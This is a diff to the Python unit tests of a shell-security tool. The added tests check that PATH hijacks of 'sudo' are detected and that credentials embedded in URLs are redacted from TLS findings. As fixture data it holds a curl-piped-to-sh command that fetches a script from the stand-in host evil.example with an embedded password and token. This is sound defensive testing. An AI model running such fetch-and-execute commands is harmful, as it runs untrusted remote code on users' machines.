@@ -422,6 +422,24 @@ class TestLocalContextResolver(unittest.TestCase):
             self.assertFalse(sys_res["hijacked"])
             self.assertEqual(sys_res["provenance"], "LOCAL_VERIFIED")
 
+            # Default PATH resolution (path_env=None) detects PATH hijacks and leading '.'
+            old_path = os.environ.get("PATH")
+            try:
+                os.environ["PATH"] = f"{td}:/usr/bin:/bin"
+                env_hijack = hs_local.resolve_command_path("sudo", check_dpkg=False)
+                self.assertTrue(env_hijack["hijacked"])
+                self.assertEqual(env_hijack["provenance"], "LOCAL_HIJACKED")
+
+                os.environ["PATH"] = ".:/usr/bin:/bin"
+                dot_hijack = hs_local.resolve_command_path("sudo", cwd=Path(td), check_dpkg=False)
+                self.assertTrue(dot_hijack["hijacked"])
+                self.assertTrue(any("'.'" in w for w in dot_hijack["warnings"]))
+            finally:
+                if old_path is None:
+                    os.environ.pop("PATH", None)
+                else:
+                    os.environ["PATH"] = old_path
+
     def test_alias_shadow_and_benign_alias(self):
         with tempfile.TemporaryDirectory() as td:
             rc = Path(td) / ".bashrc"
@@ -567,6 +585,15 @@ class TestCertifiedProvenanceAndPinning(unittest.TestCase):
         )
         self.assertEqual(spoof_rep["tier"], "P0")
         self.assertIn("sh.rustup.rs@evil.example", spoof_rep["url"])
+
+        # TLS posture evidence redacts embedded URL passwords and sensitive query values too.
+        import hearthshell_cert as hs_cert
+        tls_posture = hs_cert.analyze_command_tls_posture(
+            "curl -fsSL https://alice:s3cr3tPass@evil.example/install.sh?token=ghp_supersecret | sh"
+        )
+        ev_blob = " ".join(str(f.get("evidence", "")) for f in tls_posture.get("findings") or [])
+        self.assertNotIn("s3cr3tPass", ev_blob)
+        self.assertNotIn("ghp_supersecret", ev_blob)
 
     def test_confined_worker_preloads_url_policy_under_phase2_lockdown(self):
         if not bash_inspector.available():
